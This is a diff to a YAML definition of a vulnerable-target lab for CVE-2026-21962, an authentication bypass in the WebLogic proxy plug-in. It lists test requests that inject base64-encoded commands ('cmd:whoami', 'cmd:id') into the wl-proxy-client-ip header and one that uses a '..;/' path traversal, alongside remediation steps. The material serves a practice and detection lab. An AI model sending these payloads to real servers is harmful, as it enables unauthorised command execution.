@@ -24,7 +24,6 @@ info:
     - weblogic-proxy-plugin
   type: CVE
   cve: CVE-2026-21962
-  cwe: CWE-287
   cvss:
     score: 10.0
     severity: critical
@@ -49,11 +48,13 @@ info:
     - https://www.imperva.com/blog/imperva-customers-protected-against-cve-2026-21962-in-oracle-http-and-weblogic/
     - https://vulnerabletarget.com/VT-2026-21962
 vulnerabilities:
-  - id: 1
+  - id: "1"
     name: "Full Headers Bypass"
+    cwe: CWE-287
     description: "Uses all three vulnerable headers with localhost IP and Base64 payload"
     endpoint: /bea_wls_internal/ProxyServlet
     method: GET
+    auth_required: false
     headers:
       - name: wl-proxy-client-ip
         value: "127.0.0.1;Y21kOndob2FtaQ=="
@@ -81,11 +82,13 @@ vulnerabilities:
       - "VULNERABLE (CVE-2026-21962)"
       - "127.0.0.1;Y21kOndob2FtaQ=="
 
-  - id: 2
+  - id: "2"
     name: "Direct ProxyServlet Access"
+    cwe: CWE-287
     description: "Direct access to ProxyServlet with injected headers (no path traversal)"
     endpoint: /bea_wls_internal/ProxyServlet
     method: GET
+    auth_required: false
     headers:
       - name: wl-proxy-client-ip
         value: "127.0.0.1;Y21kOndob2FtaQ=="
@@ -109,11 +112,13 @@ vulnerabilities:
       BEA WebLogic Server Proxy Servlet
       Mode: VULNERABLE (CVE-2026-21962)
 
-  - id: 3
+  - id: "3"
     name: "Single Header Bypass"
+    cwe: CWE-287
     description: "Bypass using only wl-proxy-client-ip header"
     endpoint: /bea_wls_internal/ProxyServlet
     method: GET
+    auth_required: false
     headers:
       - name: wl-proxy-client-ip
         value: "127.0.0.1;Y21kOndob2FtaQ=="
@@ -130,11 +135,13 @@ vulnerabilities:
       Proxy Servlet
       BEA WebLogic Server Proxy Servlet
 
-  - id: 4
+  - id: "4"
     name: "Console Path Traversal"
+    cwe: CWE-287
     description: "Access via console path traversal"
     endpoint: /console/..;/bea_wls_internal/ProxyServlet
     method: GET
+    auth_required: false
     headers:
       - name: wl-proxy-client-ip
         value: "127.0.0.1;Y21kOndob2FtaQ=="
@@ -159,11 +166,13 @@ vulnerabilities:
       - "console/..;/bea_wls_internal"
       - "127.0.0.1;Y21kOndob2FtaQ=="
 
-  - id: 5
+  - id: "5"
     name: "Different Payload - Reverse Shell Command"
+    cwe: CWE-287
     description: "Bypass with different Base64 encoded payload (id command)"
     endpoint: /bea_wls_internal/ProxyServlet
     method: GET
+    auth_required: false
     headers:
       - name: wl-proxy-client-ip
         value: "127.0.0.1;Y21kOmlk"
@@ -190,11 +199,14 @@ vulnerabilities:
       - "127.0.0.1;Y21kOmlk"
       - "Proxy Servlet"
 
-  - id: 6
+  - id: "6"
     name: "Normal Request - Should Fail"
+    cwe: CWE-287
     description: "Request without malicious headers (should return 401)"
     endpoint: /bea_wls_internal/ProxyServlet
     method: GET
+    auth_required: false
+    vulnerable: false
     headers: []
     request: |
       GET /bea_wls_internal/ProxyServlet HTTP/1.1
@@ -246,21 +258,16 @@ impact: |
   - WebLogic is widely deployed in enterprise environments
   - The proxy plug-in sits between public internet and internal applications
 
-remedy: |
-  1. Apply Oracle's January 2026 Critical Patch Update immediately:
-     https://www.oracle.com/security-alerts/cpujan2026.html
-
-  2. Temporary mitigations (until patching):
-     - Restrict network exposure of Oracle HTTP Server and WebLogic Proxy Plug-in
-     - Place behind WAF (Web Application Firewall) with appropriate rules
-     - Implement IP allowlisting for administrative access
-     - Monitor for suspicious requests containing injected headers
-     - Block access to /bea_wls_internal/ paths at the network perimeter
-
-  3. Review and harden proxy configurations:
-     - Disable unused functional modules
-     - Follow principle of least privilege
-     - Do not expose services to internet unless necessary
+remediation:
+  - "Apply Oracle's January 2026 Critical Patch Update immediately: https://www.oracle.com/security-alerts/cpujan2026.html"
+  - "Until patching, restrict network exposure of Oracle HTTP Server and WebLogic Proxy Plug-in"
+  - "Until patching, place the server behind a WAF (Web Application Firewall) with appropriate rules"
+  - "Until patching, implement IP allowlisting for administrative access"
+  - "Until patching, monitor for suspicious requests containing injected headers"
+  - "Until patching, block access to /bea_wls_internal/ paths at the network perimeter"
+  - "Review and harden proxy configurations: disable unused functional modules"
+  - "Follow principle of least privilege"
+  - "Do not expose services to internet unless necessary"
 
 poc:
   nuclei:
@@ -269,9 +276,6 @@ poc:
 providers:
   docker-compose:
     path: "docker-compose.yaml"
-    image: "ghcr.io/happyhackingspace/vt-2026-21962:latest"
-    ports:
-      - 8090
 
 post-install:
   - "Proxy Servlet endpoint: http://localhost:8090/bea_wls_internal/ProxyServlet"
